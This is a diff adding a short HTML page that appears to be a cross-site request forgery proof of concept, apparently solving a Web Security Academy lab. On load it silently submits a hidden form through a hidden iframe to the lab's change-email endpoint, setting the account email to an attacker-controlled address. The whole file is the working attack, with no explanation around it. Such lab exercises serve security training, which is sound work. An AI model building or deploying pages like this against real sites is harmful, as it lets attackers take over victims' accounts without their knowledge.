@@ -1,0 +1,10 @@
+<html>
+    <body>
+        <h1>Hello World!</h1>
+        <iframe style="display:none" name="hidden-iframe"></iframe>
+        <form action="https://0a27005604a6810d80231c3100e600a4.web-security-academy.net/my-account/change-email" method="GET" target="hidden-iframe" id="hidden-form">
+            <input type="hidden" name="email" value="h3ck3r@mail.in">
+        </form>
+        <script>document.getElementById("hidden-form").submit()</script>
+    </body>
+</html>
